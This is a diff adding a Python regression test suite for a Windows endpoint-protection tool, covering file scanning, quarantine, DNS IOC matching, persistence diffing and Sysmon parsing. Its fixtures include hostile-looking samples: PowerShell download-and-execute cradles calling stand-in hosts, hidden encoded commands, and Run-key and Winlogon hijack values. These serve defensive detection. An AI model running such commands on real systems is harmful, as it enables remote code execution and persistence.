@@ -1,0 +1,253 @@
+# -*- coding: utf-8 -*-
+"""免费增强单元/回归测试（临时目录，无破坏性；不触碰 live 任务与设置）。"""
+import io, json, os, shutil, struct, sys, tempfile, time, zipfile, xml.etree.ElementTree as ET
+
+DEV = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
+sys.path.insert(0, os.path.join(DEV, "app"))
+import fileguard, quarantine, persist, dnsmon, sysaudit, sysmon_guard, heal_system
+
+ROOT = tempfile.mkdtemp(prefix="sf-free-test-")
+shutil.rmtree(ROOT, ignore_errors=True)
+os.makedirs(ROOT)
+fails = []
+
+
+def check(name, cond, detail=""):
+    print(("PASS " if cond else "FAIL ") + name + (" :: " + str(detail)[:180] if detail else ""))
+    if not cond:
+        fails.append(name)
+
+
+def mk_pe(path):
+    data = bytearray(512)
+    data[0:2] = b"MZ"
+    struct.pack_into("<I", data, 0x3C, 64)
+    data[64:68] = b"PE\x00\x00"
+    open(path, "wb").write(data)
+
+
+def mk_motw(path, zone=3):
+    try:
+        with open(path + ":Zone.Identifier:$DATA", "w", encoding="ascii") as f:
+            f.write("[ZoneTransfer]\nZoneId=%d\n" % zone)
+        return True
+    except Exception as e:
+        print("ADS write unavailable:", e)
+        return False
+
+
+# ---------------- fileguard static precheck ----------------
+print("== fileguard static ==")
+d = os.path.join(ROOT, "fg"); os.makedirs(d)
+p_pdf = os.path.join(d, "report.pdf"); open(p_pdf, "wb").write(b"%PDF-1.4 harmless")
+r = fileguard._static_analyze(p_pdf, sig_result={"kind": "unknown"})
+check("benign pdf clean/low", r["level"] in ("clean", "low"), r["level"])
+
+p_txt = os.path.join(d, "notes.txt"); open(p_txt, "w").write("hello")
+r = fileguard._static_analyze(p_txt, sig_result={"kind": "unknown"})
+check("benign txt clean", r["level"] == "clean" and r["score"] == 0, (r["level"], r["score"]))
+
+p_signed = os.path.join(d, "setup-signed.exe"); mk_pe(p_signed)
+r = fileguard._static_analyze(p_signed, sig_result={"kind": "ok", "cn": "Microsoft Corporation", "signer": "CN=Microsoft Corporation"})
+check("signed PE no MOTW not high", r["level"] in ("clean", "low"), (r["level"], r["score"], r["reasons"]))
+
+p_unsigned = os.path.join(d, "invoice.pdf.exe"); mk_pe(p_unsigned); mk_motw(p_unsigned)
+r = fileguard._static_analyze(p_unsigned, sig_result={"kind": "unsigned"})
+check("double ext + unsigned + MOTW high/critical", r["level"] in ("high", "critical"), (r["level"], r["score"]))
+check("double extension reason present", any(x["rule_id"] == "FG004" for x in r["reasons"]))
+check("MOTW reason present", any(x["rule_id"] == "FG006" for x in r["reasons"]))
+
+p_disguise = os.path.join(d, "photo.jpg"); mk_pe(p_disguise)
+r = fileguard._static_analyze(p_disguise, sig_result={"kind": "unknown"})
+check("PE disguised as jpg critical", r["level"] == "critical" and any(x["rule_id"] == "FG005" for x in r["reasons"]), (r["level"], r["score"]))
+
+p_ioc = os.path.join(d, "bcCfOw.exe"); mk_pe(p_ioc)
+r = fileguard._static_analyze(p_ioc, sig_result={"kind": "ok", "cn": "Microsoft Corporation", "signer": "CN=Microsoft Corporation"})
+check("IOC filename critical", r["level"] == "critical" and any(x["rule_id"] == "FG003" for x in r["reasons"]), r["level"])
+
+p_lnk = os.path.join(d, "发票.pdf.lnk")
+open(p_lnk, "wb").write(("powershell.exe -enc SQBFAFgA C:\\Users\\Public\\payload.ps1").encode("utf-16le"))
+r = fileguard._static_analyze(p_lnk, sig_result={"kind": "unknown"})
+check("LNK with powershell -enc writable target high+", r["level"] in ("high", "critical") and any(x["rule_id"] in ("FG013", "FG014") for x in r["reasons"]), (r["level"], r["score"], [x["rule_id"] for x in r["reasons"]]))
+
+p_ps1 = os.path.join(d, "update.ps1")
+open(p_ps1, "w", encoding="utf-8").write("powershell -WindowStyle Hidden -ExecutionPolicy Bypass -EncodedCommand SQBFAFgA; IEX (New-Object Net.WebClient).DownloadString('http://1.2.3.4/a')")
+r = fileguard._static_analyze(p_ps1, sig_result={"kind": "unknown"})
+check("suspicious script high+", r["level"] in ("high", "critical") and any(x["rule_id"] in ("FG016", "FG017") for x in r["reasons"]), (r["level"], r["score"], len(r["reasons"])))
+
+p_zip_ok = os.path.join(d, "docs.zip")
+with zipfile.ZipFile(p_zip_ok, "w") as z:
+    z.writestr("readme.txt", "hello")
+r = fileguard._static_analyze(p_zip_ok, sig_result={"kind": "unknown"})
+check("benign zip low/clean", r["level"] in ("clean", "low"), (r["level"], r["score"]))
+
+p_zip_bad = os.path.join(d, "资料.zip")
+with zipfile.ZipFile(p_zip_bad, "w") as z:
+    z.writestr("发票.pdf.lnk", "x")
+    z.writestr("setup.exe", b"MZ")
+r = fileguard._static_analyze(p_zip_bad, sig_result={"kind": "unknown"})
+check("zip with lnk/exe medium+", r["level"] in ("medium", "high", "critical") and any(x["rule_id"] == "FG019" for x in r["reasons"]), (r["level"], r["score"]))
+
+# FileGuard baseline + new file queue
+fg_root = os.path.join(ROOT, "watch"); os.makedirs(fg_root)
+mk_pe(os.path.join(fg_root, "old_setup.exe"))
+got = []
+fg = fileguard.FileGuard(on_finding=lambda res: got.append(res), run_defender=False, scan_roots=[fg_root])
+fg.scan_now(baseline=True)
+check("FileGuard baseline does not alert old file", not got and fg.ready)
+newp = os.path.join(fg_root, "new_bad.ps1")
+open(newp, "w", encoding="utf-8").write("IEX (New-Object Net.WebClient).DownloadString('http://x/a') -enc AAAA -WindowStyle Hidden")
+q1 = fg.scan_now(False)
+time.sleep(0.7)
+q2 = fg.scan_now(False)
+check("FileGuard queues new file after stabilize", os.path.normcase(newp) in q2, (q1, q2))
+for p in q2:
+    fg._process_path(p)
+check("FileGuard callback fires for high finding", any(os.path.normcase(x["path"]) == os.path.normcase(newp) and x["level"] in ("high", "critical") for x in got), [(x["name"], x["level"], x["score"]) for x in got])
+
+# ---------------- quarantine roundtrip ----------------
+print("== quarantine ==")
+qroot = os.path.join(ROOT, "q"); qidx = os.path.join(qroot, "index.json")
+old_root, old_idx = quarantine.ROOT, quarantine.INDEX
+old_lock = quarantine._lockdown
+quarantine.ROOT, quarantine.INDEX = qroot, qidx
+quarantine._lockdown = lambda path: None   # 测试进程为普通权限，跳过 ACL 限制以验证索引读写
+try:
+    src = os.path.join(ROOT, "mal.bin"); open(src, "wb").write(b"test-payload-123")
+    h = quarantine._sha256_file(src)
+    res = quarantine.quarantine_file(src, "unit test", "test")
+    check("quarantine move ok", res.get("ok") and not os.path.exists(src), res.get("msg"))
+    lst = quarantine.list_items()
+    check("quarantine list/hash", len(lst) == 1 and lst[0]["sha256"] == h and lst[0]["exists"])
+    eid = lst[0]["id"]
+    r2 = quarantine.restore(eid)
+    check("quarantine restore ok", r2.get("ok") and os.path.isfile(src) and open(src, "rb").read() == b"test-payload-123", r2.get("msg"))
+    res3 = quarantine.quarantine_file(src, "unit test 2", "test")
+    eid3 = res3["entry"]["id"]
+    r3 = quarantine.delete(eid3)
+    check("quarantine delete ok", r3.get("ok") and not any(x["id"] == eid3 for x in quarantine.list_items()))
+    check("quarantine rejects missing", not quarantine.quarantine_file(os.path.join(ROOT, "nope.exe")).get("ok"))
+finally:
+    quarantine.ROOT, quarantine.INDEX = old_root, old_idx
+    quarantine._lockdown = old_lock
+
+# ---------------- dnsmon ----------------
+print("== dnsmon ==")
+sample = """Windows IP 配置
+
+    记录名称 . . . . . . . . : update.tj5dde.com
+    记录类型 . . . . . . . . : 1
+    生存时间 . . . . . . . . : 30
+    数据长度 . . . . . . . . : 4
+    部分回答 . . . . . . . . : 1.2.3.4
+
+    记录名称 . . . . . . . . : benign.example.com
+    记录类型 . . . . . . . . : 1
+    数据长度 . . . . . . . . : 4
+    1.2.3.5
+"""
+mapping, domains = dnsmon.parse_displaydns(sample)
+check("parse ip->domain", mapping.get("1.2.3.4") == ["update.tj5dde.com"] and "benign.example.com" in domains, (mapping, domains))
+class FakeR:
+    stdout = sample.encode("mbcs", "replace")
+orig_run = dnsmon.subprocess.run
+dnsmon.subprocess.run = lambda *a, **k: FakeR()
+try:
+    dm = dnsmon.DnsMonitor()
+    fs = dm.poll()
+    check("dnsmon matches IOC domain", any(f["rule_id"] == "DNS001" and f["domain"] == "update.tj5dde.com" for f in fs), fs)
+    check("dnsmon lookup enrich", dm.lookup("1.2.3.4") == ["update.tj5dde.com"])
+finally:
+    dnsmon.subprocess.run = orig_run
+
+# ---------------- persist diff ----------------
+print("== persist diff ==")
+def empty_snap():
+    return {"run": {}, "winlogon": {"Shell": "explorer.exe", "Userinit": r"C:\Windows\system32\userinit.exe,"},
+            "appinit": {"AppInit_DLLs": "", "LoadAppInit_DLLs": 0}, "ifeo": {}, "com": {},
+            "startup": [], "browser_ext": {}, "wmi": {"filters": [], "cmdline": [], "script": [], "bindings": []}, "bits": []}
+base = empty_snap()
+check("empty baseline no findings", persist.diff_snapshots(None, base) == [], persist.diff_snapshots(None, base))
+cur1 = json.loads(json.dumps(base)); cur1["run"]["HKCU\\Run\\evil"] = "powershell -WindowStyle Hidden -enc AAAA"
+f1 = persist.diff_snapshots(base, cur1)
+check("new suspicious Run high", len(f1) == 1 and f1[0]["rule_id"] == "PS001" and f1[0]["level"] == "high", f1)
+cur2 = json.loads(json.dumps(base)); cur2["run"]["HKCU\\Run\\OneDrive"] = r"C:\Program Files\OneDrive\OneDrive.exe /background"
+f2 = persist.diff_snapshots(base, cur2)
+check("new normal Run medium", len(f2) == 1 and f2[0]["rule_id"] == "PS001" and f2[0]["level"] == "medium", f2)
+cur3 = json.loads(json.dumps(base)); cur3["winlogon"]["Shell"] = "explorer.exe, cmd.exe /c evil"
+f3 = persist.diff_snapshots(base, cur3)
+check("Winlogon change critical", any(x["rule_id"] == "PS002" and x["level"] == "critical" for x in f3), f3)
+cur4 = json.loads(json.dumps(base)); cur4["wmi"]["cmdline"] = [{"name": "ev", "cmd": "powershell -enc AAA", "executable": ""}]
+f4 = persist.diff_snapshots(base, cur4)
+check("WMI command consumer critical", any(x["rule_id"] == "PS008" and x["level"] == "critical" for x in f4), f4)
+cur5 = json.loads(json.dumps(base)); cur5["browser_ext"]["Chrome:abc"] = {"browser": "Chrome", "id": "abc", "version": "1", "name": "Evil", "permissions": ["nativeMessaging"], "dangerous": ["nativeMessaging"]}
+f5 = persist.diff_snapshots(base, cur5)
+check("browser dangerous extension high", any(x["rule_id"] == "PS007" and x["level"] == "high" for x in f5), f5)
+cur6 = json.loads(json.dumps(base)); cur6["com"]["{GUID}|InprocServer32"] = {"exe": r"C:\Users\Public\x.dll", "path": "", "hklm_exists": False}
+f6 = persist.diff_snapshots(base, cur6)
+check("COM hijack in writable path high", any(x["rule_id"] == "PS005" and x["level"] == "high" for x in f6), f6)
+# PersistScanner with mocked collector
+pfile = os.path.join(ROOT, "persist_baseline.json")
+seq = [base, cur1]
+ps = persist.PersistScanner(baseline_file=pfile, collector=lambda: seq.pop(0))
+first = ps.poll(); second = ps.poll(); third = ps.poll()
+check("PersistScanner baseline then diff once", first == [] and len(second) == 1 and second[0]["rule_id"] == "PS001" and third == [], (first, second, third))
+
+# live read-only persist collection (no alert assert beyond sanity)
+try:
+    live_snap = persist.collect_snapshot()
+    check("collect_snapshot live returns structure", isinstance(live_snap.get("run"), dict) and isinstance(live_snap.get("com"), dict) and isinstance(live_snap.get("wmi"), dict))
+    print("   live counts: run=%d startup=%d com=%d ext=%d ifeo=%d wmi_filters=%d bits=%d" % (
+        len(live_snap.get("run") or {}), len(live_snap.get("startup") or []), len(live_snap.get("com") or {}),
+        len(live_snap.get("browser_ext") or {}), len(live_snap.get("ifeo") or {}),
+        len((live_snap.get("wmi") or {}).get("filters") or []), len(live_snap.get("bits") or [])))
+    bf = persist.diff_snapshots(None, live_snap)
+    print("   live baseline findings:", [(x["rule_id"], x["level"], x["title"]) for x in bf])
+except Exception as e:
+    check("collect_snapshot live", False, repr(e))
+
+# ---------------- sysaudit read-only ----------------
+print("== sysaudit ==")
+fake_dg = {"admin": True, "ok": True, "realtime": True, "behavior": True, "ioav": True, "tamper": True,
+           "service": True, "antivirus": True, "asr_count": 12, "asr_total": 12, "asr_missing": [], "exclusions": 0, "checked_at": 1}
+au = sysaudit.audit(fake_dg)
+ids = {x["id"] for x in au["items"]}
+check("sysaudit items present", {"defender", "smartscreen", "firewall", "rdp", "smb445", "uac", "office_macro", "wsh", "hvci", "secureboot", "update"}.issubset(ids), sorted(ids))
+print("   audit counts:", au["counts"], "fixable:", au.get("fixable"))
+check("sysaudit defender risk detected", sysaudit.audit(dict(fake_dg, ok=False, realtime=False))["counts"]["risk"] >= 1)
+
+# ---------------- sysmon parsing ----------------
+print("== sysmon ==")
+xml = """<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>25</EventID><EventRecordID>100</EventRecordID><TimeCreated SystemTime="2026-12-19T01:00:00Z"/></System><EventData><Data Name="Image">C:\\Users\\Public\\a.exe</Data><Data Name="Type">Image is replaced</Data></EventData></Event>
+<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>22</EventID><EventRecordID>101</EventRecordID><TimeCreated SystemTime="2026-12-19T01:00:01Z"/></System><EventData><Data Name="QueryName">update.tj5dde.com</Data><Data Name="Image">C:\\Users\\Public\\a.exe</Data><Data Name="ProcessId">123</Data></EventData></Event>
+<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><EventID>6</EventID><EventRecordID>102</EventRecordID></System><EventData><Data Name="ImageLoaded">C:\\Temp\\evil.sys</Data><Data Name="SignatureStatus">Unavailable</Data></EventData></Event>
+<Event xmlns="http://schemas.microsoft.com/win/win/2004/08/events/event"><System><EventID>8</EventID><EventRecordID>103</EventRecordID></System><EventData><Data Name="SourceImage">C:\\Users\\Public\\a.exe</Data><Data Name="TargetImage">C:\\Program Files\\app\\b.exe</Data><Data Name="StartAddress">0x1000</Data></EventData></Event>
+"""
+evs = sysmon_guard.parse_events_xml(xml)
+check("sysmon parse events", len(evs) == 4 and evs[0]["id"] == 25 and evs[1]["id"] == 22, [(e["id"], e["record_id"]) for e in evs])
+ff = []
+for e in evs:
+    ff += sysmon_guard._event_to_finding(e)
+check("sysmon tampering critical", any(f["rule_id"] == "SM025" and f["level"] == "critical" for f in ff), ff)
+check("sysmon DNS IOC high", any(f["rule_id"] == "SM022" and f["level"] == "high" for f in ff), ff)
+check("sysmon invalid driver high", any(f["rule_id"] == "SM006" and f["level"] == "high" for f in ff), ff)
+check("sysmon remote thread medium", any(f["rule_id"] == "SM008" and f["level"] == "medium" for f in ff), ff)
+try:
+    ET.fromstring(sysmon_guard.CONFIG_XML)
+    check("sysmon config XML valid", True)
+except Exception as e:
+    check("sysmon config XML valid", False, e)
+
+# ---------------- heal_system XML ----------------
+print("== heal_system xml ==")
+x = heal_system.build_system_task_xml(r"C:\Users\x\Python\pythonw.exe", r"C:\ProgramData\SilverFoxSentinel\recovery\app\heal_system.py", r"C:\ProgramData\SilverFoxSentinel\recovery")
+check("system task XML has SYSTEM principal", "S-1-5-18" in x and "HighestAvailable" in x and "PT1M" in x and "BootTrigger" in x)
+try:
+    ET.fromstring(x.encode("utf-16"))
+    check("system task XML well-formed", True)
+except Exception as e:
+    check("system task XML well-formed", False, e)
+
+print("\nRESULT:", "ALL PASS" if not fails else ("FAILURES: " + ", ".join(fails)))
+shutil.rmtree(ROOT, ignore_errors=True)
+sys.exit(1 if fails else 0)
